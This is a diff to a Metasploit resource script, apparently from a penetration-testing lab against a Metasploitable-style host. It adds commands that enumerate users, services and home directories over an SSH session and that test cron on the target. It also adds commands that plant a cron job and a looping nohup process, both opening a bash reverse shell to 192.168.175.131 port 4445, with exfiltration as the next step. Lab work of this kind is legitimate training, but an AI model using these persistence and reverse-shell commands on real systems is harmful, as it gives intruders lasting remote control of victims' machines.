@@ -45,6 +45,8 @@ sessions -l
 
 echo === 4.4 enumeration: own console, see 4.4 block below ===
 
+echo === 4.4 users, services and home from the SSH foothold ===
+sessions -i 2 -c "id; echo ---users; cut -d: -f1 /etc/passwd | head -18; echo ---services; netstat -ant | head -14; echo ---home; ls -la /home"
 echo === 4.4 privilege escalation: reuse the account the enumeration exposed ===
 use auxiliary/scanner/ssh/ssh_login
 set USERNAME msfadmin
@@ -73,12 +75,19 @@ set ExitOnSession false
 exploit -j
 sleep 8
 jobs -l
-echo === 4.5 cron running and no firewall in the way, on the target ===
-sessions -i 2 -c "/etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -3; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---crontab-before; crontab -l 2>/dev/null"
+echo === 4.5 cron state and firewall on the target ===
+sessions -i 2 -c "date -u; /etc/init.d/cron start; sleep 2; ps aux | grep [c]ron | head -2; echo ---iptables; iptables -L -n 2>/dev/null | head -8; echo ---spool; ls -ld /var/spool/cron/crontabs; echo ---testjob; echo '* * * * * /bin/echo CRON_RAN >> /tmp/cron-test.txt' | crontab -; crontab -l; ls -l /var/spool/cron/crontabs/"
+echo === 4.5 does cron actually run a job here ===
+sleep 100
+sessions -i 2 -c "date -u; cat /tmp/cron-test.txt 2>/dev/null || echo NO_CRON_RUN; tail -8 /var/log/syslog 2>/dev/null | grep -i cron"
 echo === 4.5 install the beacon ===
 sessions -i 2 -c "(crontab -l 2>/dev/null | grep -v 4445; echo '* * * * * /bin/bash -c \"bash -i >& /dev/tcp/192.168.175.131/4445 0>&1\"') | crontab -; echo ---installed; crontab -l"
 echo === 4.5 wait for the beacon to call back by itself ===
-sleep 200
+sleep 150
+sessions -l
+echo === 4.5 the reconnecting beacon on the foothold ===
+sessions -i 2 -c "(nohup bash -c 'while true; do bash -i >& /dev/tcp/192.168.175.131/4445 0>&1; sleep 20; done' >/dev/null 2>&1 &) ; sleep 2; pgrep -fl 'dev/tcp/192.168.175.131/4445' | head -3"
+sleep 30
 sessions -l
 
 echo === 4.6 exfiltration: dummy file on the target ===
